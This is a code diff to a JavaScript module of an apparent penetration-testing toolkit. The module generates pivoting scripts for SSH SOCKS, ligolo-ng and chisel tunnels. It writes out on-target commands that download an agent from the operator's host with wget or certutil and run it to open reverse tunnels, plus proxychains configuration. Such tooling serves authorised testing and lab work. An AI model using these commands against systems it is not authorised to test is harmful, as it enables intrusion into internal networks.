@@ -27,11 +27,10 @@
     },
     {
       id: 'ssh-dynamic', label: 'SSH dynamic (SOCKS)', needs: 'ssh', bin: 'ssh', requires: ['PIVOT'],
-      teach: 'An SSH dynamic port-forward (a SOCKS proxy). All local; point proxychains at 127.0.0.1:1080.',
-      install: 'ssh is already on Kali; set a "socks5 127.0.0.1 1080" line in /etc/proxychains4.conf',
+      teach: 'An SSH dynamic port-forward (a SOCKS proxy). All local; point proxychains4 at ~/.obol/proxychains.conf.',
+      install: 'ssh is already on Kali; local kit writes ~/.obol/proxychains.conf automatically',
       setup: function () { return []; },
-      // -N (no command) kept in the foreground so you can Ctrl-C to tear the tunnel down.
-      server: function (c) { return 'ssh -D 1080 -N ' + sshTarget(c); },
+      server: function (c) { return 'ssh -D ' + (c.socksPort || '1080') + ' -N ' + sshTarget(c); },
       proxychains: true,
       onhost: function () { return []; },
     },
@@ -39,44 +38,44 @@
       id: 'ligolo', label: 'Ligolo-ng', needs: 'agent', bin: 'ligolo-proxy', requires: ['LHOST', 'SUBNET'],
       teach: 'A fast userland tunnel with a real tun interface, so your tools reach the subnet with no proxychains. Stage the agent on the target.',
       install: 'Download ligolo-proxy and the agent from the ligolo-ng releases (or the Loadout stages them).',
-      // tun + route are set up first; the proxy then runs in the FOREGROUND as its interactive console.
       setup: function (c) { return [
         'sudo ip tuntap add user "$(whoami)" mode tun ligolo 2>/dev/null || true',
         'sudo ip link set ligolo up',
         'sudo ip route replace ' + c.subnet + ' dev ligolo',
       ]; },
       consoleSteps: ['run the agent on the target (the on-host line above)', 'in the ligolo console below type:  session   (pick the agent)', 'then type:  start'],
-      server: function (c) { return 'ligolo-proxy -selfcert -laddr 0.0.0.0:' + c.port; },
+      server: function (c) { var sp = parseInt(c.port, 10); return ((sp > 0 && sp < 1024) ? 'sudo ' : '') + 'ligolo-proxy -selfcert -laddr 0.0.0.0:' + c.port; },
       proxychains: false,
       onhost: function (c) { return [agentStage(c, 'linux'), './agent -connect ' + c.lhost + ':' + c.port + ' -ignore-cert']; },
       onhostWin: function (c) { return [agentStage(c, 'windows'), '.\\agent.exe -connect ' + c.lhost + ':' + c.port + ' -ignore-cert']; },
     },
     {
       id: 'chisel', label: 'Chisel', needs: 'agent', bin: 'chisel', requires: ['LHOST'],
-      teach: 'A reliable reverse SOCKS tunnel over HTTP. Server local (foreground), client on the target; use proxychains to reach the subnet.',
+      teach: 'A reliable reverse SOCKS tunnel over HTTP. Server local (foreground), client on the target; use proxychains4 -q -f ~/.obol/proxychains.conf to reach the subnet.',
       install: 'sudo apt install -y chisel  # or download the matching client for the target OS',
       setup: function () { return []; },
-      // the server stays in the foreground to accept the reverse client and hold the tunnel open.
-      server: function (c) { return 'chisel server -p ' + c.port + ' --reverse'; },
+      server: function (c) { var sp = parseInt(c.port, 10); return ((sp > 0 && sp < 1024) ? 'sudo ' : '') + 'chisel server -p ' + c.port + ' --reverse'; },
       proxychains: true,
-      onhost: function (c) { return [agentStage(c, 'linux', 'chisel'), './chisel client ' + c.lhost + ':' + c.port + ' R:1080:socks']; },
-      onhostWin: function (c) { return [agentStage(c, 'windows', 'chisel.exe'), '.\\chisel.exe client ' + c.lhost + ':' + c.port + ' R:1080:socks']; },
+      onhost: function (c) { return [agentStage(c, 'linux', 'chisel'), './chisel client ' + c.lhost + ':' + c.port + ' R:' + (c.socksPort || '1080') + ':socks']; },
+      onhostWin: function (c) { return [agentStage(c, 'windows', 'chisel.exe'), '.\\chisel.exe client ' + c.lhost + ':' + c.port + ' R:' + (c.socksPort || '1080') + ':socks']; },
     },
   ];
 
   function sshTarget(c) { return (c.sshUser || 'user') + '@' + (c.pivotHost || 'TARGET'); }
   // The "get the agent onto the target" line (serve it from your box, pull it on the target).
   function agentStage(c, osName, bin) {
+    var defHttp = (OBOL.ports && OBOL.ports.DEFAULT_HTTP_PORT) || '80';
+    var sp = String(c.stagePort || c.lhttp_port || c.stage_port || c.http_port || ((OBOL.command && OBOL.command.resolveStagingHttpState) ? OBOL.command.resolveStagingHttpState(null, null, c).port : defHttp));
+    var srvSudo = (parseInt(sp, 10) > 0 && parseInt(sp, 10) < 1024) ? 'sudo ' : '';
+    var hostAuth = (c.lhost || 'LHOST') + (sp === '80' ? '' : (':' + sp));
     bin = bin || 'agent';
     if (osName === 'windows') {
-      // Must save WITH the .exe extension, or the `.\agent.exe -connect` line below fails with
-      // "not recognized as an internal or external command" (certutil keeps whatever name you give it).
       var winBin = /\.exe$/i.test(bin) ? bin : (bin + '.exe');
-      var wurl = 'http://' + (c.lhost || 'LHOST') + ':8000/' + winBin;
-      return 'certutil -urlcache -f ' + wurl + ' ' + winBin + '   # serve it: python3 -m http.server 8000';
+      var wurl = 'http://' + hostAuth + '/' + winBin;
+      return 'certutil -urlcache -f ' + wurl + ' ' + winBin + '   # serve it: ' + srvSudo + 'python3 -m http.server ' + sp + ' --directory ~/.obol/arsenal/www';
     }
-    var url = 'http://' + (c.lhost || 'LHOST') + ':8000/' + bin;
-    return 'wget ' + url + ' -O ' + bin + ' && chmod +x ' + bin + '   # serve it: python3 -m http.server 8000';
+    var url = 'http://' + hostAuth + '/' + bin;
+    return 'wget ' + url + ' -O ' + bin + ' && chmod +x ' + bin + '   # serve it: ' + srvSudo + 'python3 -m http.server ' + sp + ' --directory ~/.obol/arsenal/www';
   }
 
   function transports() { return TRANSPORTS.slice(); }
@@ -96,12 +95,22 @@
   // ctx the kit fills from: {lhost, pivotHost, sshUser, subnet, port, os}
   function ctxDefaults(ctx) {
     ctx = ctx || {};
+    var defPort = (OBOL.ports && OBOL.ports.DEFAULT_LIGOLO_PORT) || '11601';
+    var defSocks = (OBOL.ports && OBOL.ports.DEFAULT_SOCKS_PORT) || '1080';
+    var defHttp = (OBOL.ports && OBOL.ports.DEFAULT_HTTP_PORT) || '80';
+    var relay = String(ctx.relayPort || ctx.port || defPort);
+    var socks = String(ctx.socksPort || defSocks);
+    var stage = String(ctx.stagePort || ctx.lhttp_port || ctx.stage_port || ctx.http_port || defHttp);
     return {
       lhost: ctx.lhost || 'LHOST',
       pivotHost: ctx.pivotHost || 'FOOTHOLD',
       sshUser: ctx.sshUser || 'user',
       subnet: ctx.subnet || '10.10.10.0/24',
-      port: String(ctx.port || '11601'),
+      port: relay,
+      relayPort: relay,
+      socksPort: socks,
+      stagePort: stage,
+      proxychainsConf: ctx.proxychainsConf || '~/.obol/proxychains.conf',
       os: ctx.os || 'linux',
     };
   }
@@ -118,7 +127,7 @@
     L.push('# obol Pivot Station: the LOCAL half of a ' + t.label + ' tunnel. Run this on your Kali box.');
     L.push('# obol wrote this and the on-host half; you run both. obol never touches the target.');
     L.push('set -u');
-    L.push('LHOST="' + c.lhost + '"; PIVOT="' + c.pivotHost + '"; SUBNET="' + c.subnet + '"; PORT="' + c.port + '"');
+    L.push('LHOST="' + c.lhost + '"; PIVOT="' + c.pivotHost + '"; SUBNET="' + c.subnet + '"; PORT="' + c.port + '"; SOCKS_PORT="' + c.socksPort + '"');
     L.push('');
     // guard ONLY the vars this transport actually uses, so an SSH SOCKS tunnel (needs just the foothold)
     // does not abort on an unset LHOST or SUBNET it never references.
@@ -162,13 +171,14 @@
     L.push('fi');
     L.push(echo('[*] ' + t.label + ' local half: LHOST=' + c.lhost + '  PIVOT=' + c.pivotHost + '  SUBNET=' + c.subnet + '  PORT=' + c.port));
     (t.setup ? t.setup(c) : []).forEach(function (line) { L.push(line); });
-    // Isolated Proxychains Config (chisel and ssh-dynamic)
+    // Isolated Proxychains Config in ~/.obol/proxychains.conf (chisel and ssh-dynamic)
     if (t.proxychains) {
-      L.push('cat << \'EOF\' > ./.obol-proxychains.conf');
+      L.push('mkdir -p "$HOME/.obol"');
+      L.push('cat << EOF > "$HOME/.obol/proxychains.conf"');
       L.push('strict_chain');
       L.push('proxy_dns');
       L.push('[ProxyList]');
-      L.push('socks5 127.0.0.1 1080');
+      L.push('socks5 127.0.0.1 $SOCKS_PORT');
       L.push('EOF');
     }
     // print the ON-HOST half before we hand the terminal to the (foreground) server.
@@ -185,15 +195,16 @@
     }
     if (t.proxychains) {
       L.push(echo(''));
-      L.push(echo('[*] Isolated proxychains config written to ./.obol-proxychains.conf'));
-      L.push(echo('[*] Reach the subnet with:  proxychains4 -f ./.obol-proxychains.conf nmap -sT -Pn -p 445 <internal-host>'));
+      L.push(echo('[*] Isolated proxychains config written to ~/.obol/proxychains.conf'));
+      L.push(echo('[*] Reach the subnet with:  proxychains4 -q -f ~/.obol/proxychains.conf nmap -sT -Pn -p 445 <internal-host>'));
     } else {
       L.push(echo(''));
       L.push(echo('[*] Reach the subnet directly:  nmap -sT -Pn -p 445 <internal-host>  (routed over the tunnel)'));
     }
     L.push(echo(''));
     L.push(echo('[*] Copy and paste this line into Obol Evidence once connected:'));
-    L.push('echo "    obol:fact:pivot_active | subnet=$SUBNET | via=' + t.id + ' | host=$PIVOT"');
+    var syncPortExtra = ' | port=$PORT' + (t.proxychains ? ' | socks_port=$SOCKS_PORT' : '');
+    L.push('echo "    obol:fact:pivot_active | subnet=$SUBNET | via=' + t.id + ' | host=$PIVOT' + syncPortExtra + '"');
     L.push(echo(''));
     L.push(echo('[*] Starting ' + t.label + '. Keep this window open, it IS the tunnel. Ctrl-C to tear it down.'));
     // the server runs in the FOREGROUND so the tunnel (and, for ligolo, its console) stays alive.
@@ -225,7 +236,7 @@
   // in best-available order at runtime:
   //   1. sshuttle (if SSH credentials/access exist for the foothold and sshuttle + subnet are present)
   //   2. ligolo-ng (if ligolo-proxy is in PATH or ~/.cache/obol/bin and subnet is present)
-  //   3. chisel (if chisel is in PATH or ~/.cache/obol/bin, with isolated .obol-proxychains.conf)
+  //   3. chisel (if chisel is in PATH or ~/.cache/obol/bin, with isolated ~/.obol/proxychains.conf)
   //   4. ssh -D 1080 dynamic SOCKS (if SSH access exists)
   function autoKit(ctx, factKinds) {
     var c = ctxDefaults(ctx);
@@ -246,6 +257,10 @@
       'SSH_USER="' + c.sshUser + '"',
       'SUBNET="' + c.subnet + '"',
       'PREF_PORT="' + c.port + '"',
+      'SOCKS_PORT="' + c.socksPort + '"',
+      'STAGE_PORT="' + c.stagePort + '"',
+      'STAGE_AUTH="$LHOST"',
+      'if [ "$STAGE_PORT" != "80" ]; then STAGE_AUTH="$LHOST:$STAGE_PORT"; fi',
       'HAS_SSH="' + (hasSsh ? '1' : '0') + '"',
       '',
       '# 1. Auto-detect live VPN tun0 IP if LHOST is unset or drifted',
@@ -300,46 +315,48 @@
       '  sudo ip route replace "$SUBNET" dev ligolo',
       '  echo ""',
       '  echo "[*] Run the ON-HOST agent command on the target ($PIVOT):"',
-      '  echo "    Linux  : wget http://$LHOST:8000/agent -O /tmp/agent && chmod +x /tmp/agent && /tmp/agent -connect $LHOST:$PORT -ignore-cert"',
-      '  echo "    Windows: certutil -urlcache -f http://$LHOST:8000/agent.exe agent.exe && .\\\\agent.exe -connect $LHOST:$PORT -ignore-cert"',
+      '  echo "    Linux  : wget http://$STAGE_AUTH/agent -O /tmp/agent && chmod +x /tmp/agent && /tmp/agent -connect $LHOST:$PORT -ignore-cert"',
+      '  echo "    Windows: certutil -urlcache -f http://$STAGE_AUTH/agent.exe agent.exe && .\\\\agent.exe -connect $LHOST:$PORT -ignore-cert"',
       '  echo ""',
       '  echo "[*] In the ligolo console below type:  session  -> then type:  start"',
       '  echo "[*] Copy and paste this line into Obol Cruise/Evidence once connected:"',
-      '  echo "    obol:fact:pivot_active | subnet=$SUBNET | via=ligolo | host=$PIVOT"',
+      '  echo "    obol:fact:pivot_active | subnet=$SUBNET | via=ligolo | host=$PIVOT | port=$PORT"',
       '  echo ""',
       '  exec ligolo-proxy -selfcert -laddr "0.0.0.0:$PORT"',
       'fi',
       '',
       'if command -v chisel >/dev/null 2>&1; then',
-      '  echo "[*] Auto-selected transport: Chisel Reverse SOCKS5 (port $PORT -> 127.0.0.1:1080)"',
-      '  cat << \'EOF\' > ./.obol-proxychains.conf',
+      '  echo "[*] Auto-selected transport: Chisel Reverse SOCKS5 (port $PORT -> 127.0.0.1:$SOCKS_PORT)"',
+      '  mkdir -p "$HOME/.obol"',
+      '  cat << EOF > "$HOME/.obol/proxychains.conf"',
       'strict_chain',
       'proxy_dns',
       '[ProxyList]',
-      'socks5 127.0.0.1 1080',
+      'socks5 127.0.0.1 $SOCKS_PORT',
       'EOF',
       '  echo ""',
       '  echo "[*] Run the ON-HOST chisel client on the target ($PIVOT):"',
-      '  echo "    Linux  : wget http://$LHOST:8000/chisel -O /tmp/chisel && chmod +x /tmp/chisel && /tmp/chisel client $LHOST:$PORT R:1080:socks"',
-      '  echo "    Windows: certutil -urlcache -f http://$LHOST:8000/chisel.exe chisel.exe && .\\\\chisel.exe client $LHOST:$PORT R:1080:socks"',
+      '  echo "    Linux  : wget http://$STAGE_AUTH/chisel -O /tmp/chisel && chmod +x /tmp/chisel && /tmp/chisel client $LHOST:$PORT R:$SOCKS_PORT:socks"',
+      '  echo "    Windows: certutil -urlcache -f http://$STAGE_AUTH/chisel.exe chisel.exe && .\\\\chisel.exe client $LHOST:$PORT R:$SOCKS_PORT:socks"',
       '  echo ""',
-      '  echo "[*] Reach internal hosts with: proxychains4 -f ./.obol-proxychains.conf <command>"',
+      '  echo "[*] Reach internal hosts with: proxychains4 -q -f ~/.obol/proxychains.conf <command>"',
       '  echo "[*] Copy and paste this line into Obol Cruise/Evidence once connected:"',
-      '  echo "    obol:fact:pivot_active | subnet=$SUBNET | via=chisel | host=$PIVOT"',
+      '  echo "    obol:fact:pivot_active | subnet=$SUBNET | via=chisel | host=$PIVOT | port=$PORT | socks_port=$SOCKS_PORT"',
       '  echo ""',
       '  exec chisel server -p "$PORT" --reverse',
       'fi',
       '',
       'if [ "$PIVOT" != "FOOTHOLD" ]; then',
-      '  echo "[*] Falling back to SSH Dynamic SOCKS5 proxy on 127.0.0.1:1080..."',
-      '  cat << \'EOF\' > ./.obol-proxychains.conf',
+      '  echo "[*] Falling back to SSH Dynamic SOCKS5 proxy on 127.0.0.1:$SOCKS_PORT..."',
+      '  mkdir -p "$HOME/.obol"',
+      '  cat << EOF > "$HOME/.obol/proxychains.conf"',
       'strict_chain',
       'proxy_dns',
       '[ProxyList]',
-      'socks5 127.0.0.1 1080',
+      'socks5 127.0.0.1 $SOCKS_PORT',
       'EOF',
-      '  echo "    obol:fact:pivot_active | subnet=$SUBNET | via=ssh-dynamic | host=$PIVOT"',
-      '  exec ssh -D 1080 -N "$SSH_USER@$PIVOT"',
+      '  echo "    obol:fact:pivot_active | subnet=$SUBNET | via=ssh-dynamic | host=$PIVOT | socks_port=$SOCKS_PORT"',
+      '  exec ssh -D "$SOCKS_PORT" -N "$SSH_USER@$PIVOT"',
       'fi',
       '',
       'echo "[!] Neither ligolo-proxy, chisel, nor sshuttle was found. Run the Obol Loadout script or: sudo apt install -y sshuttle chisel"',
@@ -348,9 +365,22 @@
     return L.join('\n') + '\n';
   }
 
+  function ligoloExtras(ctx) {
+    var c = ctxDefaults(ctx);
+    return {
+      loopbackCidr: '240.0.0.1/4',
+      loopbackRouteCmd: 'sudo ip route replace 240.0.0.1/4 dev ligolo',
+      doublePivot: [
+        'listener_add --addr 0.0.0.0:' + c.port + ' --to 127.0.0.1:' + c.port + ' --tcp',
+        'sudo ip tuntap add user "$(whoami)" mode tun ligolo2 && sudo ip link set ligolo2 up',
+        'interface_create --name ligolo2'
+      ]
+    };
+  }
+
   OBOL.pivotkit = {
     transports: transports, transportById: transportById, selectTransport: selectTransport,
     localKit: localKit, autoKit: autoKit, detectTargetOs: detectTargetOs,
-    onHostLines: onHostLines, ctxDefaults: ctxDefaults,
+    onHostLines: onHostLines, ctxDefaults: ctxDefaults, ligoloExtras: ligoloExtras,
   };
 })(typeof globalThis !== 'undefined' ? globalThis : this);
